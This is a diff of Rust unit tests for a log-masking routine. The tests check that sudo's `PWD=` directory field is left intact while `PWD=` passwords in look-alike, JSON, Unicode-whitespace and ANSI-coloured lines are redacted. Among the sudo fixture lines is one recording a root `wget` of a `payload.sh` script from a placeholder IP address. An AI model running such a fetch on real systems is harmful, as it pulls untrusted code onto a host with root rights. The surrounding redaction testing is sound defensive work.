@@ -1387,8 +1387,12 @@ fn pwd_is_a_directory_in_a_sudo_entry_and_a_password_elsewhere() {
         "Mar 15 08:01:00 web-01 sudo[2001]: deploy : TTY=pts/0 ; PWD=/var/www/app ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx",
         "<30>1 2024-03-15T10:30:10.000Z web-01 sudo 4412 - admin : TTY=pts/1 ; PWD=/home/admin ; USER=root ; COMMAND=/usr/bin/apt-get update",
         "Mar 15 02:15:07 web-01 sudo[4011]: backup : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/wget http://198.51.100.12/payload.sh",
-        "alice : TTY=pts/0 ; CHROOT=/srv/jail ; PWD=/home/alice ; USER=root ; COMMAND=/bin/ls",
-        "alice : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/tmp/my dir ; USER=root ; COMMAND=/bin/ls",
+        "<30>1 2024-03-15T08:00:15.500Z web-01 sudo 5678 - deploy : TTY=pts/0 ; PWD=/var/www/app ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx",
+        "Jan 15 09:00:01 web-server-01 sudo:   deploy : TTY=pts/0 ; PWD=/opt/app ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx",
+        "sudo: alice : TTY=pts/0 ; CHROOT=/srv/jail ; PWD=/home/alice ; USER=root ; COMMAND=/bin/ls",
+        "sudo[9]: alice : 3 incorrect password attempts ; TTY=pts/0 ; PWD=/tmp/my dir ; USER=root ; COMMAND=/bin/ls",
+        "sudo: alice : failed ; HOST=h ; TTY=pts/0 ; CHROOT=/j ; PWD=/ ; USER=root ; TSID=00 ; COMMAND=/bin/ls",
+        "first\nsudo: alice : TTY=pts/0 ; PWD=/ ; USER=root ; COMMAND=/bin/ls",
     ];
     for line in sudo {
         assert_eq!(masked(line), line);
@@ -1398,12 +1402,97 @@ fn pwd_is_a_directory_in_a_sudo_entry_and_a_password_elsewhere() {
         masked(odbc),
         "Driver={ODBC Driver 18 for SQL Server};Server=tcp:<server>;Database=<database>;UID=<user_id>;PWD=[REDACTED];Encrypt=yes;TrustServerCertificate=no;MARS_Connection=Yes;WSID=app-node-01;"
     );
-    // Only sudo's layout is a directory: a password in a look-alike line, a
-    // lower-case `pwd`, or a PWD not set off by sudo's separators is masked.
+}
+
+/// A `PWD` in any layout but sudo's TTY one is masked, sudo's entry with no
+/// TTY included, and no input panics, multi-byte white space among them.
+#[test]
+fn pwd_outside_sudos_tty_layout_is_a_password() {
+    let leaks: Vec<&str> = [
+        "<85>Dec  2 02:37:40 mail.example.com sudo:    alice : PWD=/secret ; USER=root ; COMMAND=/usr/bin/true",
+        "<85>1 2026-12-02T02:37:40.174594+00:00 mail.example.com sudo - - -     alice : PWD=/secret ; USER=root ; COMMAND=/usr/bin/true",
+        "Dec  2 02:37:40 ci sudo[812]: jenkins : a password is required ; PWD=/secret ; USER=root ; COMMAND=/bin/ls",
+        "sudo: alice : HOST=web-01 ; PWD=/secret ; USER=root ; COMMAND=/bin/ls",
+        "sudo 812 - alice : PWD=secret ; USER=root ; COMMAND=/bin/ls",
+        " sudo: alice : PWD=secret ; USER=root ; COMMAND=/bin/ls",
+        " sudo - - alice : PWD=secret ; USER=root ; COMMAND=/bin/ls",
+        "hello\u{a0}world : PWD=secret",
+        "sudo:\u{a0}alice : TTY=pts/0 ; PWD=secret ; USER=root ; COMMAND=/bin/ls",
+        "sudo:\u{3000}alice : TTY=pts/0 ; PWD=secret ; USER=root",
+        "\u{3000}TTY=x ; PWD=/secret ; USER=root",
+        "TTY=\u{a0} ; PWD=secret\u{3000} ; USER=\u{202f}root",
+        "{\"a\":\"x sudo: alice : failed\",\"b\":\" ; PWD=secret ; USER=root ; COMMAND=/bin/ls\"}",
+        "{\"a\":\"x sudo: alice : TTY=1\",\"b\":\" ; PWD=secret\",\"c\":\" ; USER=root\",\"d\":\" ; COMMAND=/bin/ls\"}",
+        "{\"msg\":\"x sudo: alice : line1\\n ; PWD=secret\\n ; USER=root ; COMMAND=/bin/ls\"}",
+        "{\"a\":\"x TTY=1\",\"b\":\" ; PWD=/secret ; USER=root\"}",
+        "{\"a\":\"x TTY=1 ; PWD=/secret\",\"c\":\" ; USER=root\"}",
+        "{\"msg\":\"TTY=1 ; PWD=/secret ; USER=root\\\"\"}",
+        "msg=\" TTY=x ; PWD=/secret ; USER=r\"",
+        "msg=\"TTY=x ; PWD=/secret ; USER=r\"",
+        "TTY=x ; PWD=/secret\n ; USER=root",
+        "TTY=x\n ; PWD=/secret ; USER=root",
+        "sudo: alice : \"PWD\"=secret ; USER=root ; COMMAND=/bin/ls",
+        "sudo: alice : PWD = secret ; USER=root ; COMMAND=/bin/ls",
+        "sudo: alice : PWD=>secret ; USER=root ; COMMAND=/bin/ls",
+        "sudo: alice : PWD%3Dsecret ; USER=root ; COMMAND=/bin/ls",
+        "sudo: alice : PWD=\"secret\" ; USER=root ; COMMAND=/bin/ls",
+        "alice : TTY=x ; \"PWD\"=/secret ; USER=root",
+        "alice : TTY=x ; PWD = /secret ; USER=root",
+        "alice : TTY=x ; PWD=>/secret ; USER=root",
+        "alice : TTY=x ; PWD%3D/secret ; USER=root",
+        "alice : TTY=x ; PWD\u{ff1d}/secret ; USER=root",
+        "alice : TTY=x ; PWD=\"/secret\" ; USER=root",
+        "alice : TTY=x ; PWD='/secret' ; USER=root",
+        "alice : TTY=x ; PWD=/secret\\x ; USER=root",
+        "alice : TTY=x ; PWD=/secret ; USER=ro'ot",
+    ]
+    .into_iter()
+    .filter(|line| masked(line).contains("secret"))
+    .collect();
+    assert!(leaks.is_empty(), "{leaks:#?}");
+}
+
+/// A password in a look-alike of sudo's line, a lower-case `pwd` or a PWD not
+/// set off by sudo's separators masks to the same text with its value covered.
+#[test]
+fn pwd_in_a_sudo_look_alike_masks_its_value() {
     for (line, want) in [
         (
             "TTY=pts/0 ; PWD=hunter2 ; COMMAND=/bin/ls",
             "TTY=pts/0 ; PWD=[REDACTED] ; COMMAND=/bin/ls",
+        ),
+        // A named field before PWD reads as sudo's only in sudo's syslog line.
+        (
+            "HOST=db ; PWD=secret ; USER=sa",
+            "HOST=db ; PWD=[REDACTED] ; USER=sa",
+        ),
+        (
+            "TTY=x ; PWD=secret ; USER=sa",
+            "TTY=x ; PWD=[REDACTED] ; USER=sa",
+        ),
+        (
+            "CHROOT=/ ; PWD=secret ; USER=sa ; COMMAND=/bin/x",
+            "CHROOT=/ ; PWD=[REDACTED] ; USER=sa ; COMMAND=/bin/x",
+        ),
+        (
+            "alice : TTY=pts/0 ; PWD=secret ; USER=root ; COMMAND=/bin/ls",
+            "alice : TTY=pts/0 ; PWD=[REDACTED] ; USER=root ; COMMAND=/bin/ls",
+        ),
+        (
+            "sudo: alice : TTY=pts/0 ; PWD=secret ; USER=root",
+            "sudo: alice : TTY=pts/0 ; PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "sudo[1]: alice : HOST=h ; CHROOT=/j ; PWD=secret ; USER=root",
+            "sudo[1]: alice : HOST=h ; CHROOT=/j ; PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "sudo: alice : TTY=x ; failed ; PWD=secret ; USER=root ; COMMAND=/bin/ls",
+            "sudo: alice : TTY=x ; failed ; PWD=[REDACTED] ; USER=root ; COMMAND=/bin/ls",
+        ),
+        (
+            "sudo: alice : Uid=sa ; TTY=x ; PWD=secret ; USER=root ; COMMAND=/bin/ls",
+            "sudo: alice : Uid=sa ; TTY=x ; PWD=[REDACTED] ; USER=root ; COMMAND=/bin/ls",
         ),
         (
             "user : TTY=pts/0 ; pwd=hunter2 ; USER=root",
@@ -1417,6 +1506,79 @@ fn pwd_is_a_directory_in_a_sudo_entry_and_a_password_elsewhere() {
         (
             "Uid=sa ; PWD=hunter2 ; USER=root",
             "Uid=sa ; PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            " : PWD=hunter2 ; USER=root",
+            " : PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "alice : PWD=hunter2 ; COMMAND=/bin/ls",
+            "alice : PWD=[REDACTED] ; COMMAND=/bin/ls",
+        ),
+        (
+            "alice : pwd=hunter2 ; USER=root",
+            "alice : pwd=[REDACTED] ; USER=root",
+        ),
+        (
+            "alice :\nUid=sa ; PWD=hunter2 ; USER=root",
+            "alice :\nUid=sa ; PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "Server=db;Uid=sa : x;PWD=hunter2 ; USER=root",
+            "Server=db;Uid=sa : x;PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "conn : Server=db ; PWD=hunter2 ; USER=sa",
+            "conn : Server=db ; PWD=[REDACTED] ; USER=sa",
+        ),
+        // Without sudo's tag, a user name and COMMAND, a PWD opening the entry is a password.
+        (
+            "connection : PWD=secret ; USER=alice",
+            "connection : PWD=[REDACTED] ; USER=alice",
+        ),
+        (
+            "Server=db : PWD=hunter2 ; USER=root",
+            "Server=db : PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "Uid=sa : PWD=hunter2 ; USER=root",
+            "Uid=sa : PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "conn : failed ; PWD=hunter2 ; USER=sa",
+            "conn : failed ; PWD=[REDACTED] ; USER=sa",
+        ),
+        (
+            "connection : PWD=hunter2 ; USER=alice ; COMMAND=/bin/ls",
+            "connection : PWD=[REDACTED] ; USER=alice ; COMMAND=/bin/ls",
+        ),
+        (
+            "sudo: alice : PWD=hunter2 ; USER=root",
+            "sudo: alice : PWD=[REDACTED] ; USER=root",
+        ),
+        (
+            "sudo: alice : PWD=hunter2 ; USER=root ; TTY=x ; COMMAND=/bin/ls",
+            "sudo: alice : PWD=[REDACTED] ; USER=root ; TTY=x ; COMMAND=/bin/ls",
+        ),
+        (
+            "pseudo: alice : PWD=hunter2 ; USER=root ; COMMAND=/bin/ls",
+            "pseudo: alice : PWD=[REDACTED] ; USER=root ; COMMAND=/bin/ls",
+        ),
+        (
+            "sudo: Uid=sa : PWD=hunter2 ; USER=root ; COMMAND=/bin/ls",
+            "sudo: Uid=sa : PWD=[REDACTED] ; USER=root ; COMMAND=/bin/ls",
+        ),
+        (
+            "sudo:alice : PWD=hunter2 ; USER=root ; COMMAND=/bin/ls",
+            "sudo:alice : PWD=[REDACTED] ; USER=root ; COMMAND=/bin/ls",
+        ),
+        (
+            "sudo[]: alice : PWD=hunter2 ; USER=root ; COMMAND=/bin/ls",
+            "sudo[]: alice : PWD=[REDACTED] ; USER=root ; COMMAND=/bin/ls",
+        ),
+        (
+            "sudo: conn : failed=1 ; PWD=hunter2 ; USER=sa ; COMMAND=/bin/ls",
+            "sudo: conn : failed=1 ; PWD=[REDACTED] ; USER=sa ; COMMAND=/bin/ls",
         ),
     ] {
         assert_eq!(masked(line), want, "{line}");
@@ -2751,6 +2913,15 @@ fn long_lines(k: usize) -> Vec<String> {
         "password=\u{201c}a ".repeat(15_000 * k),
         "password: \u{201e}a ".repeat(15_000 * k),
         "TTY=x ; PWD=a ".repeat(15_000 * k),
+        "u : x:y ; PWD=a ".repeat(10_000 * k),
+        "sudo: u : PWD=a ; USER=r ; GROUP=g ; ".repeat(5_000 * k),
+        "sudo: u : HOST=h ; TTY=t ; CHROOT=c ; PWD=a ; USER=r ; ".repeat(3_000 * k),
+        " sudo: u : PWD=a".repeat(7_000 * k),
+        " sudo: u : PWD=a ; USER=r".repeat(5_000 * k),
+        "TTY=x ; PWD=/a".repeat(8_000 * k),
+        "TTY=x ; PWD=/a ; USER=r".repeat(5_000 * k),
+        "TTY=x ; PWD=/a b".repeat(8_000 * k),
+        "sudo[1]: u : x ; PWD=a ; USER=r ; ENV=e ; ".repeat(5_000 * k),
     ]
 }
 
@@ -3308,14 +3479,56 @@ fn zero_width_and_bidi_characters_inside_a_key_or_a_value_do_not_split_it() {
     }
 }
 
-/// An ANSI colour sequence between a key and its value or inside the key
-/// leaves the value masked, and the sequence stays in the text.
+/// An ANSI colour sequence between a key and its value, inside the key or
+/// closing the value leaves the value masked, and the sequence stays in the
+/// text. The first two rows are the pairs structlog's `ConsoleRenderer` and
+/// tracing-subscriber's default format write with colour on: structlog's
+/// `KeyValueColumnFormatter` in
+/// <https://github.com/hynek/structlog/blob/main/src/structlog/dev.py> and
+/// `DefaultVisitor::record_debug` in
+/// <https://github.com/tokio-rs/tracing/blob/master/tracing-subscriber/src/fmt/format/mod.rs>.
 #[test]
 fn ansi_colour_sequences_around_a_key_and_value_do_not_hide_the_value() {
     for (text, want) in [
         (
+            "\x1b[36mpassword\x1b[0m=\x1b[35mhunter2\x1b[0m \x1b[36muser\x1b[0m=\x1b[35malice\x1b[0m"
+                .to_owned(),
+            format!(
+                "\x1b[36mpassword\x1b[0m=\x1b[35m{MASK}\x1b[0m \x1b[36muser\x1b[0m=\x1b[35malice\x1b[0m"
+            ),
+        ),
+        (
+            "\x1b[3mpassword\x1b[0m\x1b[2m=\x1b[0m\"hunter2\" \x1b[3muser\x1b[0m\x1b[2m=\x1b[0m\"alice\""
+                .to_owned(),
+            format!(
+                "\x1b[3mpassword\x1b[0m\x1b[2m=\x1b[0m\"{MASK}\" \x1b[3muser\x1b[0m\x1b[2m=\x1b[0m\"alice\""
+            ),
+        ),
+        (
+            "password=\x1b[31mhunter2\x1b[0m".to_owned(),
+            format!("password=\x1b[31m{MASK}\x1b[0m"),
+        ),
+        (
+            "password: \x1b[31mhunter2\x1b[0m\x1b[1m, user: bob".to_owned(),
+            format!("password: \x1b[31m{MASK}\x1b[0m\x1b[1m, user: bob"),
+        ),
+        // A coloured scheme still reads as one, so the credentials after it are masked.
+        (
+            "token=Bearer\x1b[0m secret123 next".to_owned(),
+            format!("token={MASK} next"),
+        ),
+        (
+            "token=\x1b[1mBearer\x1b[0m secret123\x1b[0m next".to_owned(),
+            format!("token=\x1b[1m{MASK}\x1b[0m next"),
+        ),
+        // A colour sequence inside the value is part of it.
+        (
+            "password=hun\x1b[1mter2\x1b[0m next".to_owned(),
+            format!("password={MASK}\x1b[0m next"),
+        ),
+        (
             "password\x1b[0m=\x1b[31mhunter2\x1b[0m next".to_owned(),
-            format!("password\x1b[0m=\x1b[31m{MASK} next"),
+            format!("password\x1b[0m=\x1b[31m{MASK}\x1b[0m next"),
         ),
         (
             "pass\x1b[1mword=hunter2 next".to_owned(),
@@ -3323,7 +3536,7 @@ fn ansi_colour_sequences_around_a_key_and_value_do_not_hide_the_value() {
         ),
         (
             "\x1b[1;31mpassword\x1b[0m: \x1b[33mhunter2\x1b[0m".to_owned(),
-            format!("\x1b[1;31mpassword\x1b[0m: \x1b[33m{MASK}"),
+            format!("\x1b[1;31mpassword\x1b[0m: \x1b[33m{MASK}\x1b[0m"),
         ),
         (
             "password\x1b[0m\x1b[1m = \x1b[0m\x1b[32mhunter2 next".to_owned(),
